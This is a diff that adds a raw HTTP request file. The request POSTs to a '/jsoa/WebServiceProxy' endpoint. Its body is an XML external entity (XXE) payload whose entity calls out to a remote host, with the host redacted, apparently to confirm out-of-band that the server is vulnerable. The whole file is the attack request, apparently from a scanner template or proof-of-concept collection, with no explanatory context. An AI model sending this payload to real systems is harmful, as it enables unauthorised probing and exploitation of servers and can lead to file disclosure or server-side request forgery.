@@ -1,0 +1,8 @@
+POST /jsoa/WebServiceProxy HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 139
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/71.0.3578.98 Safari/537.36
+
+<?xml version="1.0" encoding="utf-8"?><!DOCTYPE aaa [<!ENTITY name SYSTEM "http://[REDACTED]/i/b2e5a7/xm0w/9kfw/" >]><name>&name;</name>
